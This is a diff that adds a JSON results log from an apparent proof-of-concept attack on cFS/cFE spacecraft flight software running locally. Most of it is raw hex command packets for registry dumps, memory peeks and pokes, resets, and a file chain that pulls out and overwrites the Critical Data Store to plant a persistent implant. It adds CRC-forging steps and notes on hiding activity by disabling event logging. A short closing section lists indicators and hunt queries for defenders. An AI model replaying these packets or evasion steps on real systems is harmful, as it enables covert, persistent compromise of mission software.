@@ -1,0 +1,272 @@
+{
+  "poc_id": "POC-27",
+  "finding_id": "CS-15",
+  "timestamp": "2026-04-28T05:59:50.117473+00:00",
+  "target": "127.0.0.1:1234",
+  "mm_mid": "0x1888",
+  "mode": {
+    "dry_run": false,
+    "aggressive": false,
+    "exec_file_implant": false,
+    "skip_reset": false
+  },
+  "phase_a": {
+    "dump_cds_registry_pkt": "1806c000004118d02f63662f6364735f72656769737472795f64756d702e646174000000000000000000000000000000000000000000000000000000000000000000000000000000",
+    "write_syslog_pkt": "1806c00100410da62f63662f65735f7379736c6f675f64756d702e747874000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+    "registry_dump_path": "/cf/cds_registry_dump.dat",
+    "cds_file_info": {
+      "found_files": [],
+      "find_results": []
+    },
+    "cds_hex_sample": null,
+    "registry_content": null,
+    "cds_evs_mentions": 0,
+    "known_cds_blocks": [
+      {
+        "name": "SC.StateData",
+        "desc": "SC RTS enable/disable state — 控制哪些 RTS 自動執行",
+        "risk": "★★★★★"
+      },
+      {
+        "name": "SC.RtsInfo",
+        "desc": "SC RTS 狀態資訊 — 含執行計數器",
+        "risk": "★★★★"
+      },
+      {
+        "name": "SC.AtsInfo",
+        "desc": "SC ATS 狀態 — 含絕對時間指令序列",
+        "risk": "★★★★★"
+      },
+      {
+        "name": "HS.AppMon",
+        "desc": "HS App 監控表 — 重啟後 watchdog 設定",
+        "risk": "★★★★★"
+      },
+      {
+        "name": "HS.MsgActs",
+        "desc": "HS Message Actions — 超時後自動送出的指令",
+        "risk": "★★★★★"
+      },
+      {
+        "name": "FM.FreeSpace",
+        "desc": "FM 磁碟狀態 — 可偽造可用空間",
+        "risk": "★★"
+      },
+      {
+        "name": "TO.DataConfig",
+        "desc": "TO 遙測輸出設定 — 重啟後 IP 仍被竄改",
+        "risk": "★★★★"
+      },
+      {
+        "name": "CI.CmdConfig",
+        "desc": "CI 指令輸入設定",
+        "risk": "★★★"
+      },
+      {
+        "name": "MM.AppState",
+        "desc": "MM 自身狀態（若 MM 使用 CDS）",
+        "risk": "★★★"
+      },
+      {
+        "name": "CFE_TBL.Reg",
+        "desc": "TBL registry CDS — 可能含 TBL 驗證資訊",
+        "risk": "★★★"
+      }
+    ]
+  },
+  "phase_b": {
+    "symbols_queried": 5,
+    "results": [
+      {
+        "symbol": "CFE_ES_Global",
+        "offset": "0x0",
+        "description": "ES 全域結構 — CDSVars 在已知偏移處",
+        "pkt_hex": "1888c0020049098b4346455f45535f476c6f62616c0000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "resolved_addr": null,
+        "log_delta": 0
+      },
+      {
+        "symbol": "CFE_ES_Global",
+        "offset": "0x400",
+        "description": "ES Global + 1024 (CDSVars.DataStoreSize estimate)",
+        "pkt_hex": "1888c0030049098f4346455f45535f476c6f62616c0000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000004000000000000",
+        "resolved_addr": null,
+        "log_delta": 0
+      },
+      {
+        "symbol": "SC_AppData",
+        "offset": "0x0",
+        "description": "SC App — 若有 CDS 則含 StateData 指標",
+        "pkt_hex": "1888c004004909c853435f417070446174610000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "resolved_addr": null,
+        "log_delta": 0
+      },
+      {
+        "symbol": "HS_AppData",
+        "offset": "0x0",
+        "description": "HS App — 若有 CDS 則含 AppMon 指標",
+        "pkt_hex": "1888c005004909c348535f417070446174610000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "resolved_addr": null,
+        "log_delta": 0
+      },
+      {
+        "symbol": "CFE_TBL_TaskData",
+        "offset": "0x0",
+        "description": "TBL — CDS 備份 table 指標",
+        "pkt_hex": "1888c006004909f14346455f54424c5f5461736b446174610000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "resolved_addr": null,
+        "log_delta": 0
+      }
+    ]
+  },
+  "phase_c": {
+    "peek_count": 4,
+    "peek_results": [
+      {
+        "address": "0x0",
+        "sym_name": "SC_AppData",
+        "num_bytes": 64,
+        "description": "SC App 狀態頭 — 含 CDS handle/指標",
+        "pkt_hex": "1888c0070051028a0801400000000000000000000000000053435f41707044617461000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "pkt_len": 88,
+        "log_delta": 0
+      },
+      {
+        "address": "0x0",
+        "sym_name": "HS_AppData",
+        "num_bytes": 64,
+        "description": "HS App 狀態頭",
+        "pkt_hex": "1888c008005102810801400000000000000000000000000048535f41707044617461000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "pkt_len": 88,
+        "log_delta": 0
+      },
+      {
+        "address": "0x0",
+        "sym_name": "CFE_ES_Global",
+        "num_bytes": 128,
+        "description": "ES Global 頭 128B — 含 CDSVars 開始部分",
+        "pkt_hex": "1888c00900510209080180000000000000000000000000004346455f45535f476c6f62616c000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "pkt_len": 88,
+        "log_delta": 0
+      },
+      {
+        "address": "0x0",
+        "sym_name": "CFE_ES_CDSMemPool",
+        "num_bytes": 64,
+        "description": "CDS MemPool 全域（若符號存在）",
+        "pkt_hex": "1888c00a005102cf080140000000000000000000000000004346455f45535f4344534d656d506f6f6c0000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "pkt_len": 88,
+        "log_delta": 0
+      }
+    ],
+    "cds_file_reads": []
+  },
+  "phase_d": {
+    "poke_count": 1,
+    "poke_results": [
+      {
+        "address": 0,
+        "sym_name": "MM_AppData",
+        "value": 1347371826,
+        "data_size": 32,
+        "description": "MM_AppData 寫入辨識碼 0x504F4332 ('POC2') — 安全示範",
+        "safe": true,
+        "cds_relevant": false,
+        "pkt_hex": "1888c00b0051039d2001000032434f5000000000000000004d4d5f41707044617461000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "pkt_len": 88,
+        "log_delta": 0
+      }
+    ],
+    "file_implant_results": [],
+    "implant_magic": "deadc0de504f43323741505401000000",
+    "implant_meaning": "0xDEADC0DE + 'POC27APT' + enable_flag + padding"
+  },
+  "phase_e": {
+    "processor_reset_pkt": "1806c00c000302fc0100",
+    "poweron_reset_pkt": "1806c00d000302ff0200",
+    "reset_executed": true,
+    "persistence_verified": false,
+    "explanation": {
+      "ProcessorReset_type1": "CDS 內容保留（植入存活）",
+      "PowerOnReset_type2": "CDS 清除（可用於清除植入痕跡）",
+      "cFE_design_intent": "CDS 設計為跨 ProcessorReset 持久儲存"
+    }
+  },
+  "phase_f": {
+    "file_attack_chain": [
+      {
+        "step": 1,
+        "action": "MM DUMP_MEM_TO_FILE",
+        "target": "/cf/cds_exfil.dat",
+        "description": "透過 MM 將 CDS 記憶體 dump 至檔案（讀取原始 CDS 結構）",
+        "pkt": null
+      },
+      {
+        "step": 2,
+        "action": "CFDP Download",
+        "target": "/cf/cds_exfil.dat",
+        "description": "POC-30 CFDP 下載 — 地面站取得 CDS 備份進行離線分析",
+        "pkt": null
+      },
+      {
+        "step": 3,
+        "action": "CFDP Upload",
+        "target": "/cf/cfe_cds_modified.dat",
+        "description": "POC-30 CFDP 上傳已植入的 CDS 檔案至衛星",
+        "pkt": null
+      },
+      {
+        "step": 4,
+        "action": "FM_COPY",
+        "target": "/cf/cfe_cds.dat",
+        "description": "FM COPY 覆寫原始 CDS 檔案（Overwrite=1）",
+        "pkt": "1882c00f00830aaa01002f63662f6366655f6364735f6d6f6469666965642e646174000000000000000000000000000000000000000000000000000000000000000000000000000000002f63662f6366655f6364732e64617400000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000"
+      },
+      {
+        "step": 5,
+        "action": "ES ProcessorReset",
+        "target": null,
+        "description": "cFE 重啟，從修改後的 cfe_cds.dat 載入 → 植入生效",
+        "pkt": "1806c010000302fc0100"
+      }
+    ],
+    "fm_cmd_mid": "0x1882",
+    "fm_copy_pkt": "1882c00f00830aaa01002f63662f6366655f6364735f6d6f6469666965642e646174000000000000000000000000000000000000000000000000000000000000000000000000000000002f63662f6366655f6364732e64617400000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+    "fm_delete_pkt": "1882c01100410cfc2f63662f6364735f657866696c2e6461740000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+    "es_reset_pkt": "1806c010000302fc0100",
+    "stealth_note": "File vector 完全繞過 MM IoC：無 MM_POKE_INF EVS 事件；FM COPY 會產生 FM_COPY_CMD_EID，但若 POC-25 已屏蔽 FM → 完全隱形"
+  },
+  "phase_g": {
+    "crc_algorithm": "CRC-32 (zlib compatible, same as CFE_ES CDS CRC_FULL_TABLE)",
+    "implant_payload": "deadc0de504f43323741505401000000",
+    "implant_crc32": "0xeb49e360",
+    "zero_payload_crc32": "0xecbb4b55",
+    "crc_poke_pkt_template": "1888c012005103c02001000060e349eb3c0000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+    "crc_field_offset_in_regentry": 60,
+    "bypass_steps": [
+      "1. PEEK CDS RegEntry → MemHandle (address of block data)",
+      "2. POKE block data = implant payload",
+      "3. Compute CRC-32(implant payload)",
+      "4. POKE RegEntry.CRC = computed CRC-32",
+      "5. ProcessorReset → cFE validates CRC → passes → implant loaded"
+    ]
+  },
+  "iocs": {
+    "evs_eids": {
+      "ES_CDS_REGISTERED_EID": "App 新增 CDS block（啟動時正常）",
+      "ES_CDS_DELETED_EID": "ES_DELETE_CDS 指令 — 可疑（為何刪除？）",
+      "ES_CDS_REGISTRY_DUMP_EID": "ES_DUMP_CDS_REGISTRY 被觸發（偵察訊號）",
+      "ES_RESTART_EID": "ES ProcessorReset 被外部指令觸發",
+      "MM_POKE_INF_EID": "MM POKE 至 CDS 區域（若 CDS 在 RAM 中）",
+      "FM_COPY_CMD_EID": "FM_COPY /cf/cfe_cds.dat — 高危告警"
+    },
+    "hunt_queries": [
+      "docker exec <cfs> strings /ram/cfe_evs.log | grep -iE 'cds|ProcessorReset|FM.*copy'",
+      "sha256sum /cf/cfe_cds.dat | compare_with_baseline",
+      "docker exec <cfs> strings /cf/cds_registry_dump.dat | grep -v '^$'",
+      "docker exec <cfs> strings /ram/cfe_evs.log | grep -c 'cFE Startup'"
+    ],
+    "bypass_with_poc25": "POC-25 DISABLE_APP_EVENT_TYPE CFE_ES + CFE_FM 後：ES_RESTART_EID / FM_COPY_CMD_EID 均被屏蔽 → 完全隱形",
+    "file_integrity_note": "唯一無法繞過的偵測：CDS 備份檔 SHA256 基線比對。需在攻擊前已建立 /cf/cfe_cds.dat 的 hash baseline。"
+  }
+}
